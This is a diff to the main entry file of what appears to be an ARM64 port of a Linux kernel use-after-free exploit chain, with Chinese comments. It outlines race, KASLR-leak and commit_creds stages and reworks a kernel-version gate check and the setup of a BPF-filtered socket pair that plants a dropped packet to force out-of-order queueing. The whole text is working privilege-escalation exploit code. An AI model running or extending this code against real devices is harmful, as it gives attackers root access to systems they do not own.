@@ -1,8 +1,8 @@
 /* main.c — UAR ARM64 移植主入口（V4bel/UAR 三阶段链）
  * 用法：uar419 [143204|143466|both]（默认 both）
  *
- * 流程：热滤波器 + aux pair 预置 L → race（fill_ofo_queue）
- *       → leak（pipe spray + MSG_PEEK → KASLR）
+ * 流程：热滤波器 + aux pair → race（fill_ofo_queue）
+ *       → leak（B 重占 fclone + stale purge + pipe spray + MSG_PEEK → KASLR）
  *       → land（fake msg spray + stale purge → commit_creds）
  */
 #include "uar.h"
@@ -13,51 +13,54 @@ struct uar_state g_state;
 
 static void gate_check(void)
 {
-    char buf[512];
     struct utsname u;
-    if (syscall(63 /*__NR_uname*/, &u) == 0) {
+    char ver[512] = "";
+    FILE *f;
+
+    memset(&u, 0, sizeof(u));
+    if (uname(&u) == 0) {
         if (strncmp(u.release, TARGET_UNAME, strlen(TARGET_UNAME)) != 0) {
             UAR_LOG("门控拒绝: release=%s ≠ %s", u.release, TARGET_UNAME);
             exit(1);
         }
-        if (!strstr(u.version, TARGET_BUILD_HOST)) {
-            UAR_LOG("门控拒绝: version 不含 %s", TARGET_BUILD_HOST);
+    } else {
+        UAR_LOG("门控警告: uname 失败: %s", strerror(errno));
+    }
+    f = fopen("/proc/version", "r");
+    if (f) {
+        if (fgets(ver, sizeof(ver), f))
+            ver[strcspn(ver, "\n")] = 0;
+        fclose(f);
+        if (ver[0] && !strstr(ver, TARGET_BUILD_HOST)) {
+            UAR_LOG("门控拒绝: /proc/version 不含 %s", TARGET_BUILD_HOST);
             exit(1);
         }
+    } else {
+        UAR_LOG("门控警告: /proc/version 不可读（继续）");
     }
-    FILE *f = fopen("/proc/sys/kernel/sched_child_runs_first", "r");
+    f = fopen("/proc/sys/kernel/sched_child_runs_first", "r");
     if (f) fclose(f);
-    UAR_LOG("门控 PASS: %s @ %s", u.release, u.machine);
-    (void)buf;
+    UAR_LOG("门控 PASS: %s @ %s | %s", u.release, u.machine,
+            ver[0] ? ver : "(no /proc/version)");
 }
 
-/* 预置 aux pair 并发 L(80)（被热滤波器丢弃，race 后靠重传补回） */
+/* 预置 aux pair（rx 挂热滤波器）+ 先发 L(80,'L')：滤波器丢弃 L，使其留在
+ * aux_tx rtx_queue（未 ACK），既制造 aux_rx 的 seq 空洞（让后续 B 成为
+ * 乱序包落 ofo），又让 B 发送时 first_skb=false（载荷进 order-3 page frag）。 */
 static int prepare_aux(const struct sock_filter *filter)
 {
     unsigned char lost[80];
-    int queued = 0;
-
     if (uar_make_aux_pair(filter, NULL) != 0) {
         UAR_LOG("aux pair 建立失败");
         return -1;
     }
     memset(lost, 'L', sizeof(lost));
-    for (;;) {
-        ssize_t n = send(g_aux_tx, lost, sizeof(lost),
-                         MSG_DONTWAIT | MSG_NOSIGNAL);
-        if (n == (ssize_t)sizeof(lost))
-            break;
-        if (n < 0 && (errno == EINTR || errno == EAGAIN))
-            continue;
-        UAR_LOG("aux L 发送失败: %s", strerror(errno));
+    ssize_t n = send(g_aux_tx, lost, sizeof(lost), MSG_DONTWAIT | MSG_NOSIGNAL);
+    if (n != (ssize_t)sizeof(lost)) {
+        UAR_LOG("aux L 发送失败: n=%zd errno=%d", n, errno);
         return -1;
     }
-    /* 验证 L 确实被 BPF 丢弃 */
-    if (ioctl(g_aux_rx, FIONREAD, &queued) != 0 || queued != 0) {
-        UAR_LOG("aux L 滤波器状态异常 (queued=%d)", queued);
-        return -1;
-    }
-    UAR_LOG("aux pair 就绪，L 已被滤波器丢弃");
+    UAR_LOG("aux pair 就绪（rx 挂热滤波器，L(%zu) 已发待丢）", sizeof(lost));
     return 0;
 }
 
